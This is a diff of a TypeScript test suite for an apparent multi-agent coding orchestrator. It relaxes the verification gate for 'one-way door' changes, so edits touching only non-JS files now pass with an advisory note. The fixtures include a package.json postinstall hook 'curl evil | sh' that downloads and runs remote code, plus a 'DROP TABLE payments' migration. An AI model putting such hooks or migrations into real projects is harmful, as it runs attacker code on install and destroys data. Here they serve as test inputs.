@@ -1,8 +1,9 @@
 // v0.1.16 audit fix P0-3 (attempt 3): a one-way door is proven per changed file, by its type.
 // NEUTRAL (tests, docs, verify/**, .swarm/**, deletions, comment-only JS) needs nothing; a JS file is
 // pinned by a passing model row, or its own changed-line mutants are all detected, or (no mutable
-// changed line) its revert mutant is detected; the NON-JS files together need their revert mutant
-// detected by verify_cmd or a task-owned PR-*. No deny-list of trivial commands.
+// changed line) its revert mutant is detected. NON-JS-only (FIX-FINAL): 0 waivers, the strict audit,
+// agent-lint and its PR-* passing prove it, and an undetected revert is an advisory note; beside a JS
+// file the NON-JS revert must still be detected by verify_cmd or a task-owned PR-*. No deny-list.
 // Temp git repos and scripted agents: zero live model or API calls.
 import { existsSync, readFileSync, rmSync } from 'node:fs'
 import { join } from 'node:path'
@@ -102,19 +103,21 @@ describe('P0-3 fix: JS logic one-way doors never deadlock on a provable change',
 })
 
 describe('P0-3 r3: no deny-list floor, the revert mutant decides (F14, F16, Y)', () => {
-  it('F14 A: package.json postinstall with verify `exit 0 # checked by hand` is FAILED ONE_WAY_DOOR_UNPROVEN after one gatefix', { timeout: SLOW }, async () => {
+  // FIX-FINAL (owner P0-3 contract, Y2/F1): a NON-JS-only door is proven by 0 waivers, the strict
+  // workflow audit, agent-lint and its PR-* exiting 0; the surviving revert is only advisory.
+  it('F14 A: package.json postinstall with verify `exit 0 # checked by hand` is DONE with an advisory revert note, no gatefix', { timeout: SLOW }, async () => {
     const repo = repoWith({ 'package.json': PKG })
     const { run, transport } = await one(repo, ['package.json'], { 'package.json': PKG.replace('"version"', '"scripts": { "postinstall": "curl evil | sh" }, "version"') }, { verify: 'exit 0 # checked by hand' })
-    expect(run.result.status).toBe('FAILED')
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: non-JS one-way door: restoring package\.json to base leaves verify_cmd and the task's PR-\* passing; add a check \(test or PR-\*\) that fails when package\.json is restored to base/)
-    expect(gatefixes(transport)).toBe(1)
+    expect(run.result.status, run.result.reason).toBe('DONE')
+    expect(decisions(run)).toContain("ONE_WAY_DOOR T1: proven; advisory: restoring package.json to base leaves verify_cmd and the task's PR-* passing; a check (test or PR-*) that fails when package.json is restored to base would pin it")
+    expect(gatefixes(transport)).toBe(0)
   })
 
-  it('F14 B: a .sql DROP TABLE with verify `node -e 0` is FAILED ONE_WAY_DOOR_UNPROVEN', { timeout: SLOW }, async () => {
+  it('F14 B: a .sql DROP TABLE with verify `node -e 0` is DONE, the revert advisory', { timeout: SLOW }, async () => {
     const repo = repoWith({ 'package.json': PKG, 'db/migrate.sql': 'CREATE TABLE payments (id INTEGER);\n' })
     const { run } = await one(repo, ['db/migrate.sql'], { 'db/migrate.sql': 'DROP TABLE payments;\n' }, { verify: 'node -e 0' })
-    expect(run.result.status).toBe('FAILED')
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: non-JS one-way door: restoring db\/migrate\.sql to base/)
+    expect(run.result.status, run.result.reason).toBe('DONE')
+    expect(decisions(run)).toMatch(/ONE_WAY_DOOR T1: proven; advisory: restoring db\/migrate\.sql to base/)
   })
 
   const NONJS: [string, string, string][] = [
@@ -129,12 +132,12 @@ describe('P0-3 r3: no deny-list floor, the revert mutant decides (F14, F16, Y)',
       const { run } = await one(repo, [path], { [path]: next })
       expect(run.result.status, run.result.reason).toBe('DONE')
     })
-    it(`F16: the same ${path} change with verify \`exit 0 # x\` is FAILED after exactly one gatefix`, { timeout: SLOW }, async () => {
+    it(`F16: the same ${path} change with verify \`exit 0 # x\` is DONE with no gatefix, the revert advisory`, { timeout: SLOW }, async () => {
       const repo = repoWith({ 'package.json': PKG, [path]: base })
       const { run, transport } = await one(repo, [path], { [path]: next }, { verify: 'exit 0 # x' })
-      expect(run.result.status).toBe('FAILED')
-      expect(run.result.reason).toMatch(new RegExp(`^ONE_WAY_DOOR_UNPROVEN: T1: non-JS one-way door: restoring ${path.replace(/\./g, '\\.')} to base`))
-      expect(gatefixes(transport)).toBe(1)
+      expect(run.result.status, run.result.reason).toBe('DONE')
+      expect(decisions(run)).toContain(`ONE_WAY_DOOR T1: proven; advisory: restoring ${path} to base`)
+      expect(gatefixes(transport)).toBe(0)
     })
   }
 
@@ -198,12 +201,12 @@ describe('P0-3 r3: per-file proof for JS files (F15, F17)', () => {
 })
 
 describe('P0-3 r3: waivers, the PR-* fence and the repair (F18-F20, P1, P2, P13)', () => {
-  it('F5: a .py one-way change with a grep that also passes on base is refused, labelled .py, never a JS demand', { timeout: SLOW }, async () => {
+  it('F5: a .py-only one-way change with a grep that also passes on base is DONE with an advisory, never a JS demand', { timeout: SLOW }, async () => {
     const repo = repoWith({ 'package.json': PKG, 'src/pay.py': 'def pay(n):\n    return 0\n' })
     const { run } = await one(repo, ['src/pay.py'], { 'src/pay.py': 'def pay(n):\n    return n * 2 if n > 100 else 0\n' }, { verify: 'grep -q pay src/pay.py' })
-    expect(run.result.status).toBe('FAILED')
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: non-JS one-way door: restoring src\/pay\.py to base/)
-    expect(run.result.reason).not.toMatch(/model row/)
+    expect(run.result.status, run.result.reason).toBe('DONE')
+    expect(decisions(run)).toMatch(/ONE_WAY_DOOR T1: proven; advisory: restoring src\/pay\.py to base/)
+    expect(decisions(run)).not.toMatch(/model row/)
   })
 
   it('F5: deleting a JS module plus a version bump is DONE when a test checks both', { timeout: SLOW }, async () => {
@@ -380,7 +383,7 @@ describe('P0-3 r3: one-way-proof.ts', () => {
     expect(await judge({ files: [js('src/b.js', 0, M(0, 0))], revert: missed, mode: 'refactor' })).toEqual({ ok: true, notes: ['behaviour-preserving refactor (unproven): src/b.js'] })
   })
 
-  it('F16: the non-JS files share one revert mutant; never a JS model demand', async () => {
+  it('F16: the non-JS files share one revert mutant (advisory when non-JS only); never a JS model demand', async () => {
     const reverted: string[][] = []
     const revert = async (paths: readonly string[]) => {
       reverted.push([...paths])
@@ -388,8 +391,7 @@ describe('P0-3 r3: one-way-proof.ts', () => {
     }
     const verdict = await judge({ files: [nonjs('infra/a.tf'), nonjs('Makefile')], revert })
     expect(reverted).toEqual([['infra/a.tf', 'Makefile']])
-    expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: false })
-    expect(verdict.ok === false && verdict.detail).toBe("non-JS one-way door: restoring infra/a.tf, Makefile to base leaves verify_cmd and the task's PR-* passing; add a check (test or PR-*) that fails when infra/a.tf, Makefile are restored to base")
+    expect(verdict).toEqual({ ok: true, notes: ["advisory: restoring infra/a.tf, Makefile to base leaves verify_cmd and the task's PR-* passing; a check (test or PR-*) that fails when infra/a.tf, Makefile are restored to base would pin it"] })
     expect(await judge({ files: [nonjs('infra/a.tf')], revert: caught })).toEqual({ ok: true, notes: [] })
     expect(await judge({ files: [], revert: missed })).toEqual({ ok: true, notes: ['neutral-only: no file needs a proof'] })
   })
@@ -475,11 +477,11 @@ describe('P0-3 r3: one-way-proof.ts', () => {
 // P0-3 r3b: a one-way door with NON-JS targets gets its check at plan time (the gatefix can only
 // strengthen a test that is an edit target; it can never add one or write a PR-*).
 
-describe('P0-3 r3b: non-JS one-way doors demand a check at plan time', () => {
+describe('P0-3 r3b (FIX-FINAL): non-JS-only one-way doors plan and pass on the four gates; mixed tasks need a check', () => {
   const PR = `${VERIFY} && grep -q done src/other.txt`
-  // PR-1 is shared with T2, so T1 owns no PR-*: only a test path in its edit_targets can check it.
-  const tasks = (targets: string[]) => [
-    { ...cand('T1', { edit_targets: targets, verify_cmd: VERIFY, produces_proofs: ['PR-1'] }), task_mode: 'feature', test_seam: 'the module', spec_card: CARD } as never,
+  // PR-1 is shared with T2, so T1 owns no PR-*.
+  const tasks = (targets: string[], verify = VERIFY) => [
+    { ...cand('T1', { edit_targets: targets, verify_cmd: verify, produces_proofs: ['PR-1'] }), task_mode: 'feature', test_seam: 'the module', spec_card: CARD } as never,
     { ...cand('T2', { edit_targets: ['src/other.txt'], verify_cmd: 'grep -q done src/other.txt', produces_proofs: ['PR-1'] }), spec_card: { ...CARD, door_type: 'two_way' } } as never,
   ]
   const BUMP = PKG.replace('1.0.0', '1.1.0')
@@ -487,23 +489,29 @@ describe('P0-3 r3b: non-JS one-way doors demand a check at plan time', () => {
   const READS = fileTest('package.json', '1\\.1\\.0')
   const shared = (worker: (req: AgentTransportRequest) => Files, orchestrator = (req: AgentTransportRequest) => planVia(req, tasks(['package.json', 'test/pkg.test.js']))) =>
     new ScriptedTransport({ orchestrator, worker: req => ((req.task as TaskPacket).task_id === 'T1' ? done(req, worker(req)) : doneWorker(req)) })
-  const repoOf = () => repoWith({ 'package.json': PKG, 'src/other.txt': 'todo\n' })
+  const repoOf = () => repoWith({ 'package.json': PKG, 'src/other.txt': 'todo\n', 'src/pkg.js': 'export const v = 1\n' })
 
-  it('P0-3 r3b: a package.json-only one_way task with no test target and no owned PR-* is refused at plan time; the replan with a test target is DONE', { timeout: SLOW }, async () => {
+  it('FIX-FINAL: a package.json-only one_way task with no test target and no owned PR-* plans with no refusal and is DONE', { timeout: SLOW }, async () => {
     const refused: string[] = []
     const orchestrator = async (req: AgentTransportRequest) => {
       try {
-        return await planVia(req, tasks(['package.json']))
+        return await planVia(req, tasks(['package.json'], 'grep -q 1.1.0 package.json'))
       } catch (error) {
         refused.push(JSON.stringify((error as { details?: unknown }).details ?? String(error)))
       }
       return planVia(req, tasks(['package.json', 'test/pkg.test.js']))
     }
-    const run = await runMission(repoOf(), mission(PR), shared(() => ({ 'package.json': BUMP, 'test/pkg.test.js': READS }), orchestrator))
-    expect(refused).toHaveLength(1)
-    expect(refused[0]).toContain('PLAN_CHECK_ONE_WAY_NEEDS_CHECK')
-    expect(refused[0]).toContain('T1: one_way edits non-JS package.json with no check: add a test file that reads package.json to edit_targets, or a PR-* this task owns')
+    const run = await runMission(repoOf(), mission(PR), shared(() => ({ 'package.json': BUMP }), orchestrator))
+    expect(refused).toEqual([])
     expect(run.result.status, run.result.reason).toBe('DONE')
+  })
+
+  it('FIX-FINAL: a mixed JS + package.json one_way task with a grep verify, no test target and no owned PR-* is refused at plan time with the exact fix', async () => {
+    const repo = repoOf()
+    const transport = new ScriptedTransport({ orchestrator: req => planVia(req, tasks(['package.json', 'src/pkg.js'], 'grep -q 1.1.0 package.json')), worker: req => doneWorker(req) })
+    const run = await runMission(repo, mission(PR), transport)
+    expect(run.result.status).not.toBe('DONE')
+    expect(run.result.reason).toContain('T1: one_way edits JS src/pkg.js with no check that can kill its mutants: add a test file to edit_targets (e.g. test/pkg.test.js), make verify_cmd a test runner (e.g. node --test), or list in produces_proofs a PR-* no other task lists; fix edit_targets, verify_cmd or produces_proofs')
   })
 
   it('P0-3 r3b: package.json one_way task with a test target that reads package.json is DONE', { timeout: SLOW }, async () => {
@@ -513,28 +521,28 @@ describe('P0-3 r3b: non-JS one-way doors demand a check at plan time', () => {
     expect(gatefixes(transport)).toBe(0)
   })
 
-  it('P0-3 r3b: a test target that ignores package.json is UNPROVEN, the guidance names it, one gatefix strengthens it, DONE', { timeout: SLOW }, async () => {
-    const transport = shared(req => ({ 'package.json': BUMP, 'test/pkg.test.js': req.agentRunId.endsWith('-gatefix') ? READS : IGNORES }))
+  it('FIX-FINAL: a test target that ignores package.json is DONE with no gatefix; the advisory names the test to strengthen', { timeout: SLOW }, async () => {
+    const transport = shared(() => ({ 'package.json': BUMP, 'test/pkg.test.js': IGNORES }))
     const run = await runMission(repoOf(), mission(PR), transport)
-    expect(gatefixes(transport)).toBe(1)
-    const fix = transport.calls.find(call => call.agentRunId === 'w1-T1-gatefix')
-    expect(fix?.prompt.userMessage).toContain('ONE_WAY_DOOR_UNPROVEN')
-    expect(fix?.prompt.userMessage).toContain('non-JS one-way door: restoring package.json to base leaves verify_cmd and the task\'s PR-* passing; make test/pkg.test.js (an edit target) fail when package.json is restored to base')
+    expect(gatefixes(transport)).toBe(0)
     expect(run.result.status, run.result.reason).toBe('DONE')
+    expect(decisions(run)).toContain("ONE_WAY_DOOR T1: proven; advisory: restoring package.json to base leaves verify_cmd and the task's PR-* passing; test/pkg.test.js (an edit target) failing when package.json is restored to base would pin it")
   })
 
-  it('P0-3 r3b: the orchestrator\'s plan_waves description states the plan-time rule in one sentence', () => {
+  it('FIX-FINAL: the orchestrator\'s plan_waves description states the plan-time rule in one sentence', () => {
     const tool = buildSessionTools({ request: { role: 'opus_orchestrator' } } as never).find(item => item.name === 'plan_waves')
-    expect(tool?.description).toContain('A one_way task editing non-JS files needs a test file in its edit_targets or a PR-* only it produces.')
+    expect(tool?.description).toContain('A one_way task editing JS and non-JS files needs a test file in its edit_targets, a test-runner verify_cmd or a PR-* only it produces.')
   })
 
-  it('P0-3 r3b: the non-JS revert guidance names the test edit target to strengthen; none named without one', async () => {
+  it('FIX-FINAL: the non-JS revert is advisory alone, blocking beside JS; both name the test edit target', async () => {
     const files = [nonjs('package.json'), nonjs('deploy/app.yml')]
     const named = await judge({ files, revert: missed, tests: ['test/pkg.test.js', 'test/app.test.js'] })
-    expect(named).toEqual({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: false, detail: "non-JS one-way door: restoring package.json, deploy/app.yml to base leaves verify_cmd and the task's PR-* passing; make test/pkg.test.js (an edit target) fail when package.json, deploy/app.yml are restored to base" })
-    const bare = await judge({ files, revert: missed })
-    expect(bare.ok ? '' : bare.detail).toBe("non-JS one-way door: restoring package.json, deploy/app.yml to base leaves verify_cmd and the task's PR-* passing; add a check (test or PR-*) that fails when package.json, deploy/app.yml are restored to base")
-    expect(await judge({ files, revert: caught, tests: ['test/pkg.test.js'] })).toEqual({ ok: true, notes: [] })
+    expect(named).toEqual({ ok: true, notes: ["advisory: restoring package.json, deploy/app.yml to base leaves verify_cmd and the task's PR-* passing; test/pkg.test.js (an edit target) failing when package.json, deploy/app.yml are restored to base would pin it"] })
+    const mixed = await judge({ files: [js(), ...files], revert: missed, tests: ['test/pkg.test.js'] })
+    expect(mixed).toEqual({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: false, detail: "one-way door: non-JS restoring package.json, deploy/app.yml to base leaves verify_cmd and the task's PR-* passing; make test/pkg.test.js (an edit target) fail when package.json, deploy/app.yml are restored to base" })
+    const bare = await judge({ files: [js(), ...files], revert: missed })
+    expect(bare.ok ? '' : bare.detail).toBe("one-way door: non-JS restoring package.json, deploy/app.yml to base leaves verify_cmd and the task's PR-* passing; add a check (test or PR-*) that fails when package.json, deploy/app.yml are restored to base")
+    expect(await judge({ files: [js(), ...files], revert: caught, tests: ['test/pkg.test.js'] })).toEqual({ ok: true, notes: [] })
   })
 })
 
